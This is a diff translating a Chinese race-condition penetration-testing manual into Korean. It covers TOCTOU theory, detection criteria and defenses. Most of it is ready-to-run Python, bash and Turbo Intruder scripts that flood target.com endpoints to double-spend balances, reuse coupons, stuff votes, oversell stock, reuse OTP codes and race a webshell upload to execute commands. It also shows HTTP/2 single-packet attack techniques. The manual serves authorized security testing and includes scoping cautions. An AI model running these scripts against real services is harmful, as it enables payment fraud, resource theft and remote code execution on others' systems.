@@ -1,37 +1,37 @@
-> 结构：上半原有是主线（支付/券/库存）；下半补充加深（HTTP/2 单包、Turbo Intruder）。支付/券竞态先看原有，单包手法再开补充。
+> 구조: 상반부의 기존 내용이 메인 라인(결제/쿠폰/재고); 하반부는 보강 심화(HTTP/2 단일 패킷, Turbo Intruder). 결제/쿠폰 레이스는 기존 내용을 먼저 보고, 단일 패킷 기법은 보강을 다시 연다.
 >
-> 与 `src-value-hunting` 冲突时以 rules 为准。验证码并发只为打通登录/改密才报；纯短信轰炸不写。
+> `src-value-hunting`과 충돌할 때는 rules를 기준으로 한다. 인증번호 동시성은 로그인/비밀번호 변경을 뚫기 위해서만 보고; 순수 SMS 폭탄은 작성하지 않는다.
 
-## 一、原有知识库
+## 1. 기존 지식 베이스
 
-# 竞态条件测试手册
+# 레이스 컨디션 테스트 매뉴얼
 
-## 一、竞态条件原理
+## 1. 레이스 컨디션의 원리
 
 ### TOCTOU (Time-of-Check to Time-of-Use)
 
 ```
-正常流程:
-1. 检查条件（如余额是否充足）
-2. 执行操作（扣款）
+정상 흐름:
+1. 조건 확인(예: 잔액 충분 여부)
+2. 작업 수행(차감)
 
-竞态条件:
-线程A: 检查余额100 → 扣款50
-线程B: 检查余额100 → 扣款50
-结果: 余额应为0，实际可能为50或-50
+레이스 조건:
+스레드 A: 잔액 100 확인 → 50 차감
+스레드 B: 잔액 100 확인 → 50 차감
+결과: 잔액은 0이어야 하지만 실제로는 50 또는 -50일 수 있음
 ```
 
-对象存储配了「不存在则回源」、检测和真正下载拆开时：对同一 key 边 PUT 边 DELETE，可绕过「先看对象在不在」。见 `ssrf-test.md`「COS 回源竞态」。**见了回源再打**，不是每站必打。
+객체 스토리지에 “존재하지 않으면 오리진 회귀”가 설정되어 있고, 검사와 실제 다운로드가 분리되어 있을 때: 동일 key에 대해 PUT과 DELETE를 동시에 수행하면 “객체가 존재하는지 먼저 확인”하는 로직을 우회할 수 있다. `ssrf-test.md`의 「COS 오리진 회귀 경쟁」 참고. **오리진 회귀가 확인되면 그때 공격**하라, 모든 사이트에서 반드시 공격할 필요는 없다.
 
 ---
 
-## 二、高危场景识别
+## 2. 고위험 시나리오 식별
 
-### 2.1 优惠券/红包领取
+### 2.1 쿠폰/홍바오 수령
 
 ```python
-# 一次性资源重复获取
-# 场景: 优惠券限领1次，但并发请求可领多次
+# 일회성 리소스 중복 획득
+# 시나리오: 쿠폰은 1회만 받을 수 있지만 동시 요청으로 여러 번 받을 수 있음
 
 import requests
 import threading
@@ -44,18 +44,18 @@ def claim():
     r = requests.post(url, headers=headers, json=data)
     print(r.json())
 
-# 并发50次
+# 50회 동시 실행
 threads = [threading.Thread(target=claim) for _ in range(50)]
 [t.start() for t in threads]
 [t.join() for t in threads]
 
-# 检查账户是否领到多张优惠券
+# 계정이 여러 장의 쿠폰을 받았는지 확인
 ```
 
-### 2.2 余额/积分消费（双花攻击）
+### 2.2 잔액/포인트 소비(이중 지불 공격)
 
 ```python
-# 场景: 余额100，同时发起2笔100的消费
+# 시나리오: 잔액 100, 동시에 100 소비 2건 발생
 
 import asyncio
 import aiohttp
@@ -77,13 +77,13 @@ async def main():
 
 asyncio.run(main())
 
-# 检查: 是否成功消费超过余额的金额
+# 확인: 잔액을 초과한 금액이 성공적으로 소비되었는지
 ```
 
-### 2.3 投票/点赞（重复计数）
+### 2.3 투표/좋아요(중복 집계)
 
 ```bash
-# 场景: 每人限投1票，但并发可投多票
+# 시나리오: 1인당 1표 제한이지만 동시에 여러 표 투표 가능
 
 for i in $(seq 1 20); do
   curl -X POST "https://target.com/api/vote" \
@@ -92,14 +92,14 @@ for i in $(seq 1 20); do
 done
 wait
 
-# 检查目标的票数是否增加超过1
+# 대상의 표 수가 1을 초과해 증가했는지 확인
 ```
 
-### 2.4 文件上传后删除
+### 2.4 파일 업로드 후 삭제
 
 ```python
-# 场景: 上传 webshell → 系统检测到恶意 → 删除
-# 利用: 上传后立即并发访问，在删除前执行
+# 시나리오: webshell 업로드 → 시스템이 악성 감지 → 삭제
+# 익스플로잇: 업로드 후 즉시 동시 접근하여 삭제 전에 실행
 
 import requests
 import threading
@@ -112,20 +112,20 @@ def access():
     for _ in range(100):
         r = requests.get("https://target.com/uploads/shell.php?c=id")
         if r.status_code == 200:
-            print("成功执行:", r.text)
+            print("성공적으로 실행:", r.text)
             break
 
-# 线程1上传，线程2疯狂访问
+# 스레드1 업로드, 스레드2가 폭발적으로 접근
 t1 = threading.Thread(target=upload)
 t2 = threading.Thread(target=access)
 t1.start()
 t2.start()
 ```
 
-### 2.5 限量抢购（库存超卖）
+### 2.5 한정 수량 타임 세일(재고 초과 판매)
 
 ```python
-# 场景: 商品库存10，但100人同时下单
+# 시나리오: 상품 재고 10, 그러나 100명이 동시에 주문
 
 import requests
 import threading
@@ -140,25 +140,25 @@ threads = [threading.Thread(target=buy) for _ in range(100)]
 [t.start() for t in threads]
 [t.join() for t in threads]
 
-# 检查: 是否有超过10个订单成功
+# 확인: 10개를 초과하는 주문이 성공했는지
 ```
 
-### 2.6 验证码验证
+### 2.6 인증 코드 검증
 
 ```python
-# 场景: 验证码验证后失效，但并发提交可绕过
+# 시나리오: 인증 코드가 검증 후 만료되지만 동시 제출로 우회 가능
 
 import requests
 import threading
 
-code = "123456"  # 获取到的验证码
+code = "123456"  # 획득한 인증 코드
 
 def submit():
     r = requests.post("https://target.com/api/verify",
         json={"phone": "13800138000", "code": code})
     print(r.json())
 
-# 并发提交同一验证码
+# 동일 인증 코드 동시 제출
 threads = [threading.Thread(target=submit) for _ in range(10)]
 [t.start() for t in threads]
 [t.join() for t in threads]
@@ -166,42 +166,42 @@ threads = [threading.Thread(target=submit) for _ in range(10)]
 
 ---
 
-## 三、测试工具与方法
+## 3. 테스트 도구 및 방법
 
-### 3.1 HTTP/2 单包攻击（Single Packet Attack）
+### 3.1 HTTP/2 단일 패킷 공격(Single Packet Attack)
 
-**原理**: HTTP/2 多路复用允许在一个 TCP 包内发送多个请求，消除网络抖动，所有请求几乎同时到达服务器。
+**원리**: HTTP/2 멀티플렉싱은 하나의 TCP 패킷 안에서 여러 요청을 전송할 수 있게 하여 네트워크 지터를 제거하고, 모든 요청이 거의 동시에 서버에 도착하도록 한다.
 
-#### h2load 用法
+#### h2load 사용법
 
 ```bash
-# 安装 h2load (nghttp2)
+# h2load 설치 (nghttp2)
 # Ubuntu: apt install nghttp2-client
 # macOS: brew install nghttp2
 
-# 发送50个并发请求，使用1个连接，每个连接最多50个流
+# 동시 요청 50개 전송, 연결 1개 사용, 연결당 최대 50개 스트림
 h2load -n 50 -c 1 -m 50 \
   -H "Authorization: Bearer TOKEN" \
   -d '{"couponId":"NEWUSER100"}' \
   -H "Content-Type: application/json" \
   https://target.com/api/coupon/claim
 
-# 参数说明:
-# -n: 总请求数
-# -c: 并发连接数（设为1确保单包）
-# -m: 每个连接的最大并发流数
-# -d: POST 数据
-# -H: 请求头
+# 매개변수 설명:
+# -n: 총 요청 수
+# -c: 동시 연결 수(1로 설정해 단일 패킷 보장)
+# -m: 연결당 최대 동시 스트림 수
+# -d: POST 데이터
+# -H: 요청 헤더
 ```
 
-#### Python httpx 实现
+#### Python httpx 구현
 
 ```python
 import httpx
 import asyncio
 
 async def single_packet_attack():
-    """HTTP/2 单包攻击"""
+    """HTTP/2 단일 패킷 공격"""
     url = "https://target.com/api/coupon/claim"
     headers = {
         "Authorization": "Bearer TOKEN",
@@ -209,9 +209,9 @@ async def single_packet_attack():
     }
     data = {"couponId": "NEWUSER100"}
     
-    # 使用 HTTP/2
+    # HTTP/2 사용
     async with httpx.AsyncClient(http2=True) as client:
-        # 在同一连接上并发发送请求
+        # 동일한 연결에서 요청을 동시에 전송
         tasks = [
             client.post(url, headers=headers, json=data)
             for _ in range(50)
@@ -219,17 +219,17 @@ async def single_packet_attack():
         responses = await asyncio.gather(*tasks)
         
         for i, resp in enumerate(responses):
-            print(f"请求 {i+1}: {resp.status_code} - {resp.text}")
+            print(f"요청 {i+1}: {resp.status_code} - {resp.text}")
 
 asyncio.run(single_packet_attack())
 ```
 
-### 3.2 Turbo Intruder（Burp 插件）
+### 3.2 Turbo Intruder(Burp 플러그인)
 
 ```python
 # Burp → Extender → BApp Store → Turbo Intruder
 
-# 脚本示例（在 Turbo Intruder 中使用）
+# 스크립트 예제 (Turbo Intruder에서 사용)
 def queueRequests(target, wordlists):
     engine = RequestEngine(endpoint=target.endpoint,
                           concurrentConnections=1,
@@ -253,7 +253,7 @@ import aiohttp
 import time
 
 async def race_condition_test(url, headers, data, count=50):
-    """通用竞态条件测试"""
+    """일반 경쟁 조건 테스트"""
     
     async def send_request(session, index):
         start = time.time()
@@ -267,38 +267,38 @@ async def race_condition_test(url, headers, data, count=50):
                 "result": result
             }
     
-    # 创建连接池，复用连接
+    # 연결 풀 생성, 연결 재사용
     connector = aiohttp.TCPConnector(limit=1, limit_per_host=1)
     async with aiohttp.ClientSession(connector=connector) as session:
-        # 预热连接
+        # 연결 예열
         await session.post(url, headers=headers, json=data)
         
-        # 并发发送
+        # 동시 전송
         tasks = [send_request(session, i) for i in range(count)]
         results = await asyncio.gather(*tasks)
         
         return results
 
-# 使用示例
+# 사용 예시
 url = "https://target.com/api/coupon/claim"
 headers = {"Authorization": "Bearer TOKEN"}
 data = {"couponId": "NEWUSER100"}
 
 results = asyncio.run(race_condition_test(url, headers, data, 50))
 
-# 分析结果
+# 결과 분석
 success_count = sum(1 for r in results if r['status'] == 200)
-print(f"成功请求数: {success_count}/50")
+print(f"성공 요청 수: {success_count}/50")
 
-# 检查响应时间分布（越接近说明并发度越高）
+# 응답 시간 분포 확인 (값이 가까울수록 동시성이 높음)
 times = [r['elapsed'] for r in results]
-print(f"最快: {min(times):.3f}s, 最慢: {max(times):.3f}s, 平均: {sum(times)/len(times):.3f}s")
+print(f"최소: {min(times):.3f}s, 최대: {max(times):.3f}s, 평균: {sum(times)/len(times):.3f}s")
 ```
 
-### 3.4 curl 并发
+### 3.4 curl 동시성
 
 ```bash
-# 简单并发（网络抖动较大，效果较差）
+# 단순 동시 실행(네트워크 지터가 커서 효과가 떨어짐)
 for i in $(seq 1 50); do
   curl -X POST "https://target.com/api/coupon/claim" \
     -H "Authorization: Bearer TOKEN" \
@@ -307,7 +307,7 @@ for i in $(seq 1 50); do
 done
 wait
 
-# 使用 GNU Parallel（更好的并发控制）
+# GNU Parallel 사용(더 나은 동시성 제어)
 seq 1 50 | parallel -j 50 \
   'curl -X POST "https://target.com/api/coupon/claim" \
    -H "Authorization: Bearer TOKEN" \
@@ -317,31 +317,31 @@ seq 1 50 | parallel -j 50 \
 
 ---
 
-## 四、判断标准
+## 4. 판단 기준
 
-### 如何确认竞态条件成功
+### 경쟁 조건이 성공했는지 확인하는 방법
 
-#### 4.1 余额/积分变化
+#### 4.1 잔액/포인트 변화
 
 ```python
-# 测试前记录余额
+# 테스트 전 잔액 기록
 before = get_balance()
 
-# 执行竞态测试
+# 레이스 테스트 실행
 race_condition_test(...)
 
-# 测试后检查余额
+# 테스트 후 잔액 확인
 after = get_balance()
 
-# 判断
+# 판정
 if before - after > expected_deduction:
-    print("竞态条件成功: 扣款异常")
+    print("레이스 컨디션 성공: 차감 이상")
 ```
 
-#### 4.2 重复记录
+#### 4.2 중복 기록
 
 ```sql
--- 检查数据库是否有重复记录
+-- 데이터베이스에 중복 레코드가 있는지 확인
 SELECT coupon_id, user_id, COUNT(*) as count
 FROM user_coupons
 WHERE user_id = 'TEST_USER'
@@ -349,44 +349,44 @@ GROUP BY coupon_id, user_id
 HAVING count > 1;
 ```
 
-#### 4.3 库存异常
+#### 4.3 재고 이상
 
 ```python
-# 检查订单数是否超过库存
+# 주문 수가 재고를 초과하는지 확인
 orders = get_orders(goods_id="LIMITED_ITEM")
 stock = get_stock(goods_id="LIMITED_ITEM")
 
 if len(orders) > stock:
-    print(f"库存超卖: 库存{stock}，订单{len(orders)}")
+    print(f"재고 초과 판매: 재고{stock}, 주문{len(orders)}")
 ```
 
-#### 4.4 响应内容分析
+#### 4.4 응답 내용 분석
 
 ```python
-# 分析所有响应
+# 모든 응답 분석
 results = race_condition_test(...)
 
 success_responses = [r for r in results if r['status'] == 200]
-print(f"成功响应数: {len(success_responses)}")
+print(f"성공 응답 수: {len(success_responses)}")
 
-# 检查响应中的业务状态码
+# 응답의 비즈니스 상태 코드 확인
 business_success = [r for r in success_responses 
                    if r['result'].get('code') == 0]
-print(f"业务成功数: {len(business_success)}")
+print(f"비즈니스 성공 수: {len(business_success)}")
 
-# 如果业务成功数 > 1（对于一次性资源）→ 竞态条件存在
+# 비즈니스 성공 수 > 1(일회성 리소스의 경우) → 경쟁 조건 존재
 ```
 
 ---
 
-## 五、WooYun 实战模式
+## 5. WooYun 실전 모드
 
-### 5.1 支付场景
+### 5.1 결제 시나리오
 
 ```python
-# 案例: 余额100，同时发起2笔100的支付
-# 期望: 第二笔失败
-# 实际: 两笔都成功，余额变为-100
+# 사례: 잔액 100, 동시에 100 결제 2건을 시작
+# 기대: 두 번째 거래 실패
+# 실제: 두 건 모두 성공, 잔액 -100으로 변경
 
 async def double_spend_attack():
     url = "https://target.com/api/pay"
@@ -404,19 +404,19 @@ async def double_spend_attack():
             print(await r.json())
 ```
 
-### 5.2 优惠券场景
+### 5.2 쿠폰 시나리오
 
 ```python
-# 案例: 同一优惠券并发使用多次
-# 期望: 只能使用1次
-# 实际: 使用了10次
+# 사례: 동일 쿠폰을 여러 번 동시 사용
+# 기대: 1회만 사용 가능
+# 실제: 10회 사용됨
 
 async def coupon_reuse_attack():
     url = "https://target.com/api/order/create"
     headers = {"Authorization": "Bearer TOKEN"}
     data = {
         "goodsId": "ITEM123",
-        "couponId": "DISCOUNT50"  # 50元优惠券
+        "couponId": "DISCOUNT50"  # 50위안 쿠폰
     }
     
     async with aiohttp.ClientSession() as session:
@@ -425,15 +425,15 @@ async def coupon_reuse_attack():
         results = await asyncio.gather(*tasks)
         
         success = sum(1 for r in results if r.status == 200)
-        print(f"成功使用优惠券 {success} 次")
+        print(f"쿠폰을 {success}회 성공적으로 사용")
 ```
 
-### 5.3 签到/积分场景
+### 5.3 출석/포인트 시나리오
 
 ```python
-# 案例: 并发签到获得多倍积分
-# 期望: 每日签到1次，获得10积分
-# 实际: 并发签到20次，获得200积分
+# 사례: 동시 체크인으로 여러 배 포인트 획득
+# 기대: 매일 출석 체크 1회, 10포인트 획득
+# 실제: 동시 출석 체크 20회, 200포인트 획득
 
 async def checkin_race():
     url = "https://target.com/api/checkin"
@@ -449,26 +449,26 @@ async def checkin_race():
 
 ---
 
-## 六、高级技巧
+## 6. 고급 기법
 
-### 6.1 延迟释放（Delay Release）
+### 6.1 지연 해제（Delay Release）
 
 ```python
-# 在检查和执行之间插入延迟，增加竞态窗口
+# 검사와 실행 사이에 지연을 넣어 레이스 윈도우를 늘림
 
-# 服务端伪代码:
+# 서버 측 의사 코드:
 # balance = get_balance(user_id)
 # if balance >= amount:
-#     time.sleep(0.1)  # 人为延迟
+#     time.sleep(0.1)  # 인위적 지연
 #     deduct_balance(user_id, amount)
 
-# 攻击: 在这0.1秒内发送多个请求
+# 공격: 이 0.1초 동안 여러 요청을 보냄
 ```
 
-### 6.2 连接复用
+### 6.2 연결 재사용
 
 ```python
-# 复用 TCP 连接，减少握手时间，提高并发度
+# TCP 연결을 재사용하여 핸드셰이크 시간을 줄이고 동시성을 높임
 
 import requests
 from requests.adapters import HTTPAdapter
@@ -477,15 +477,15 @@ session = requests.Session()
 adapter = HTTPAdapter(pool_connections=1, pool_maxsize=1)
 session.mount('https://', adapter)
 
-# 所有请求使用同一连接
+# 모든 요청이 동일한 연결을 사용
 for _ in range(50):
     session.post(url, headers=headers, json=data)
 ```
 
-### 6.3 时间窗口探测
+### 6.3 시간 윈도우 프로빙
 
 ```python
-# 先探测操作耗时，找到最佳攻击窗口
+# 먼저 작업 소요 시간을 측정해 최적의 공격 창을 찾습니다
 
 import time
 
@@ -498,55 +498,55 @@ def measure_timing():
         times.append(elapsed)
     
     avg_time = sum(times) / len(times)
-    print(f"平均响应时间: {avg_time:.3f}s")
+    print(f"평균 응답 시간: {avg_time:.3f}s")
     
-    # 如果响应时间 > 100ms，竞态窗口较大
+    # 응답 시간이 > 100ms이면 레이스 윈도우가 큽니다
     return avg_time
 
-# 根据响应时间调整并发数
+# 응답 시간에 따라 동시성 수를 조정합니다
 avg_time = measure_timing()
 if avg_time > 0.1:
-    concurrent_count = 100  # 窗口大，增加并发
+    concurrent_count = 100  # 창이 크므로 동시성 증가
 else:
-    concurrent_count = 20   # 窗口小，减少并发
+    concurrent_count = 20   # 창이 작으므로 동시성 감소
 ```
 
 ---
 
-## 七、防护检测
+## 7. 방어 탐지
 
 ```python
-# 检测是否有竞态保护
+# 레이스 보호 여부를 확인
 
-# 1. 数据库锁（悲观锁）
-# 特征: 并发请求时，后续请求等待前一个完成
-# 检测: 观察响应时间是否呈阶梯状增长
+# 1. 데이터베이스 잠금(비관적 잠금)
+# 특징: 동시 요청 시 후속 요청은 이전 요청이 완료되기를 기다림
+# 탐지: 응답 시간이 계단식으로 증가하는지 관찰
 
-# 2. 乐观锁（版本号）
-# 特征: 并发请求时，只有一个成功，其他返回"版本冲突"
-# 检测: 观察失败响应的错误信息
+# 2. 낙관적 잠금(버전 번호)
+# 특징: 동시 요청 시 하나만 성공하고 나머지는 "버전 충돌"을 반환
+# 탐지: 실패 응답의 오류 메시지를 관찰
 
-# 3. 分布式锁（Redis）
-# 特征: 类似数据库锁
-# 检测: 响应时间分析
+# 3. 분산 잠금(Redis)
+# 특징: 데이터베이스 잠금과 유사
+# 탐지: 응답 시간 분석
 
-# 4. 幂等性设计
-# 特征: 重复请求返回相同结果，不产生副作用
-# 检测: 多次发送相同请求，观察结果是否一致
+# 4. 멱등성 설계
+# 특징: 반복 요청은 동일한 결과를 반환하며 부작용이 없음
+# 검사: 동일한 요청을 여러 번 보내 결과가 일치하는지 확인
 ```
 
 ---
 
-## 九、注意事项
+## 9. 주의 사항
 
-1. **测试范围**: 只在自己的测试账号上测试，不要影响其他用户
-2. **测试强度**: 并发数不要过大（建议 ≤ 50），避免 DoS
-3. **数据恢复**: 测试后检查账户状态，如有异常及时报告
-4. **PoC 证据**: 保存测试前后的余额/积分截图，以及所有请求响应
+1. **테스트 범위**: 자신의 테스트 계정에서만 테스트하고 다른 사용자에게 영향을 주지 마세요
+2. **테스트 강도**: 동시 접속 수를 너무 크게 하지 말고(권장 ≤ 50), DoS를 피하세요
+3. **데이터 복구**: 테스트 후 계정 상태를 확인하고 이상이 있으면 즉시 보고하세요
+4. **PoC 증거**: 테스트 전후의 잔액/포인트 스크린샷과 모든 요청 응답을 저장하세요
 
 ---
 
-## 二、补充：race-condition
+## 2. 보충: race-condition
 
 ### race-condition
 
